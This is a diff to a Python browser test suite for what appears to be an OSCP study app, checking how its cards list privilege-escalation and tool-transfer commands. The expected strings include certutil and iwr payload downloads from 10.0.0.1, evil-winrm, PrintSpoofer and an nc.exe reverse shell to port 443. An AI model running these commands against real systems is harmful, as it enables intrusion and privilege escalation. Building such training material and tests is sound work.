@@ -216,7 +216,7 @@ with atlas(960, 1200) as (page, js, qsa, texts, attrs, errors):
     cmds = [c for _, c in prim]
     chk('the evil-winrm route reads proxy, http, connect, iwr, file check, kill, start, check, autoroute, verify',
         cmds[0].startswith('sudo ligolo-proxy') and 'http.server 8081' in cmds[1] and cmds[2].startswith('evil-winrm')
-        and cmds[3].startswith('iwr') and cmds[4] == 'cmd /c "dir C:\\Windows\\Temp\\agent.exe"' and 'Stop-Process' in cmds[5] and cmds[6].startswith('Start-Process')
+        and cmds[3].startswith('iwr') and cmds[4] == 'cmd /c "if exist C:\\Windows\\Temp\\agent.exe (echo OK) else (echo MISSING)"' and 'Stop-Process' in cmds[5] and cmds[6].startswith('Start-Process')
         and cmds[7] == 'Get-Process agent' and cmds[8] == 'autoroute' and cmds[9].startswith('nmap'), str([c[:30] for c in cmds]))
     chk('no other route leaks into the evil-winrm view',
         not any(c.startswith(('certutil', 'smbclient', 'scp ', 'impacket-wmiexec', 'taskkill')) for c in cmds), str([c[:20] for c in cmds]))
@@ -393,8 +393,11 @@ with atlas(960, 1200) as (page, js, qsa, texts, attrs, errors):
             fold:[...c.querySelectorAll('.fallback-wrap .cmd-block')].filter(b=>!b.classList.contains('access-hide')).map(b=>[b.querySelector('code.cmd-code').textContent,(b.querySelector('.fallback-when')||{}).textContent||''])}""", cid)
     w = rv('v3-sa-37')
     chk('WinPEAS card on an RDP box: Remmina, then the tsclient copy, then the file check, then the run',
-        w['on'] == ['RDP'] and w['steps'][1] == '' and w['steps'][2] == 'copy \\\\tsclient\\evil\\winPEASx64.exe C:\\Windows\\Temp\\wp.exe'
-        and w['steps'][3] == 'cmd /c "if exist C:\\Windows\\Temp\\wp.exe (echo OK) else (echo MISSING)"' and w['steps'][4].startswith('start /b'), str(w['steps'][:6]))
+        w['on'] == ['RDP'] and w['steps'][5] == '' and w['steps'][6] == 'copy \\\\tsclient\\evil\\winPEASx64.exe C:\\Windows\\Temp\\wp.exe'
+        and w['steps'][7] == 'cmd /c "if exist C:\\Windows\\Temp\\wp.exe (echo OK) else (echo MISSING)"' and w['steps'][8].startswith('start /b'), str(w['steps'][:9]))
+    chk('FIRST LOOK is one command per line, no & chaining, sc.exe not sc',
+        w['steps'][:5] == ['whoami /all', 'systeminfo | findstr /B /C:"OS Name" /C:"OS Version"', 'netstat -ano | findstr LISTENING',
+                           'sc.exe query state= all | findstr /i "SERVICE_NAME"', 'schtasks /query /fo LIST | findstr "TaskName"'], str(w['steps'][:5]))
     chk('xfreerdp3 folds under Remmina, certutil and iwr fold under the copy with the share-name note',
         any(c.startswith('xfreerdp3') and 'Remmina is not set up' in t for c, t in w['fold'])
         and any(c.startswith('certutil') and "dir \\\\tsclient shows the share name if it isn't evil" in t for c, t in w['fold'])
@@ -413,8 +416,18 @@ with atlas(960, 1200) as (page, js, qsa, texts, attrs, errors):
         alts[-3:] == ['copy \\\\tsclient\\evil\\Seatbelt.exe C:\\Windows\\Temp\\sb.exe',
                       'cmd /c "if exist C:\\Windows\\Temp\\sb.exe (echo OK) else (echo MISSING)"',
                       'C:\\Windows\\Temp\\sb.exe -group=user'], str(alts[-3:]))
-    js("setAccessChoice('v3-sa-37','evil-winrm / rev shell');renderAll()"); page.wait_for_timeout(500)
+    on = js("return [...document.querySelectorAll('.task-card[data-id=\"v3-sa-37\"] .access-bar:not(.shell-bar) .access-chip')].map(c=>c.textContent)")
+    chk('WinPEAS picker: cmd (rev shell) · PowerShell (evil-winrm) · RDP', on[1:] == ['cmd (rev shell)', 'PowerShell (evil-winrm)', 'RDP'], str(on))
+    js("setAccessChoice('v3-sa-37','PowerShell (evil-winrm)');renderAll()"); page.wait_for_timeout(500)
+    pw = rv('v3-sa-37')
+    chk('PowerShell route: no & chaining, no start /b, no curl -o; iwr -OutFile folded, foreground run, download back',
+        not any(__import__('re').sub(r"'[^']*'|\"[^\"]*\"|\\d?>&\\d", '', c).count('&') for c in pw['steps'])
+        and not any(c.startswith('start /b') or c.startswith('curl ') for c in pw['steps'] + [f for f, _ in pw['fold']])
+        and any(c.startswith('iwr http://10.0.0.1:8081/winPEASx64.exe -OutFile') for c, _ in pw['fold'])
+        and 'C:\\Windows\\Temp\\wp.exe > C:\\Windows\\Temp\\wp.txt' in pw['steps'] and 'download C:\\Windows\\Temp\\wp.txt wp.txt' in pw['steps'], str(pw['steps']))
+    js("setAccessChoice('v3-sa-37','cmd (rev shell)');renderAll()"); page.wait_for_timeout(500)
     sb = rv('v3-sa-37')
+    chk('cmd route: start /b run, no evil-winrm download', any(c.startswith('start /b') for c in sb['steps']) and not any(c.startswith('download ') for c in sb['steps']), str(sb['steps']))
     chk('shell route: Seatbelt by certutil, curl -o and iwr folded, check, -group=user; winPEAS has the same chain',
         'certutil -urlcache -f http://10.0.0.1:8081/Seatbelt.exe C:\\Windows\\Temp\\sb.exe' in sb['steps']
         and any(c.startswith('curl http://10.0.0.1:8081/Seatbelt.exe -o ') for c, _ in sb['fold'])
@@ -422,8 +435,8 @@ with atlas(960, 1200) as (page, js, qsa, texts, attrs, errors):
         and any(c.startswith('curl http://10.0.0.1:8081/winPEASx64.exe -o ') for c, _ in sb['fold'])
         and sb['steps'].index('C:\\Windows\\Temp\\sb.exe -group=user') == sb['steps'].index('cmd /c "if exist C:\\Windows\\Temp\\sb.exe (echo OK) else (echo MISSING)"') + 1
         and any(c == 'C:\\Windows\\Temp\\sb.exe -group=all' and 'thorough but noisy' in t for c, t in sb['fold']), str(sb['steps']))
-    chk('no dir-based file check left on the WinPEAS card',
-        not js("return data.find(i=>i.id==='v3-sa-37').alternatives.some(a=>a.cmd.startsWith('cmd /c \\\"dir'))"))
+    chk('no dir-based file check left on any card',
+        not js("return data.some(i=>(i.commands||[]).concat(i.alternatives||[]).some(a=>a.cmd.startsWith('cmd /c \\\"dir C:')))"))
     rd = js("""const r=data.find(i=>i.id==='v4-wpe-read');return [r.title,r.alternatives.filter(a=>a.step).map(a=>a.links.map(l=>l[0]))]""")
     chk('reading card renamed for all three tools, with PowerUp and Seatbelt blocks linking their cards',
         rd[0].startswith('Reading winPEAS / PowerUp / Seatbelt') and ['v3-sa-38', 'v3-wpe-10', 'v3-sa-42'] in rd[1]
@@ -434,16 +447,16 @@ with atlas(960, 1200) as (page, js, qsa, texts, attrs, errors):
     chk('the sectioned card still shows its install warning', 'Not in stock Kali' in js("return document.querySelector('.task-card[data-id=\"v3-sa-37\"] .cmd-list').textContent"))
     p = rv('v3-sa-39')
     chk('Potato card on RDP: Remmina primary, copies, a ps/gp file check before ps.exe -i',
-        p['on'] == ['RDP'] and '' in p['steps'] and p['steps'].index('cmd /c "dir C:\\Windows\\Temp\\ps.exe C:\\Windows\\Temp\\gp.exe"') < p['steps'].index('C:\\Windows\\Temp\\ps.exe -i -c cmd'), str(p['steps']))
+        p['on'] == ['RDP'] and '' in p['steps'] and p['steps'].index('cmd /c "for %f in (ps.exe gp.exe) do @if exist C:\\Windows\\Temp\\%f (echo OK %f) else (echo MISSING %f)"') < p['steps'].index('C:\\Windows\\Temp\\ps.exe -i -c cmd'), str(p['steps']))
     js("setAccessChoice('v3-sa-39','evil-winrm');renderAll()"); page.wait_for_timeout(500)
     p = rv('v3-sa-39')
     chk('Potato card on evil-winrm: the nc.exe check sits right before PrintSpoofer',
-        p['steps'][p['steps'].index('C:\\Windows\\Temp\\ps.exe -c "C:\\Windows\\Temp\\nc.exe 10.0.0.1 443 -e cmd.exe"') - 1].startswith('cmd /c "dir C:\\Windows\\Temp\\nc.exe'), str(p['steps']))
+        p['steps'][p['steps'].index('C:\\Windows\\Temp\\ps.exe -c "C:\\Windows\\Temp\\nc.exe 10.0.0.1 443 -e cmd.exe"') - 1].startswith('cmd /c "for %f in (nc.exe'), str(p['steps']))
     bad = js("""const T=/certutil -urlcache|iwr |Invoke-WebRequest|tsclient/;
       return data.filter(i=>['v3-sa-37','v3-sa-39','v3-sa-42c','v3-sa-42d','v3-ad-1','v3-shell-2','v4-ad-lowpriv','v3-sa-postwin','v3-sa-postwin-standalone','v3-pivot-0'].includes(i.id))
         .filter(i=>{const L=(i.commands||[]).concat(i.alternatives||[]);
           const rdp=L.filter(c=>/RDP/.test(c.route||''));
-          return !(rdp.some(c=>c.step&&/Remmina profile/.test(c.explanation))&&rdp.some(c=>c.cmd.startsWith('xfreerdp3'))&&rdp.some(c=>c.cmd.startsWith('copy \\\\\\\\tsclient'))&&rdp.some(c=>c.cmd.startsWith('certutil'))&&L.some(c=>c.cmd.startsWith('cmd /c "dir C:')||c.cmd.startsWith('cmd /c "if exist C:')))}).map(i=>i.id)""")
+          return !(rdp.some(c=>c.step&&/Remmina profile/.test(c.explanation))&&rdp.some(c=>c.cmd.startsWith('xfreerdp3'))&&rdp.some(c=>c.cmd.startsWith('copy \\\\\\\\tsclient'))&&rdp.some(c=>c.cmd.startsWith('certutil'))&&L.some(c=>c.cmd.startsWith('cmd /c "dir C:')||c.cmd.startsWith('cmd /c "if exist C:')||c.cmd.startsWith('cmd /c "for %f in')))}).map(i=>i.id)""")
     chk('every tool-transfer card has the full RDP route and a file check', bad == [], str(bad))
     js("localStorage.removeItem('oscp-atlas-access');localStorage.removeItem('oscp-atlas-lastroute');setLastRoute('');save();fields()")
 
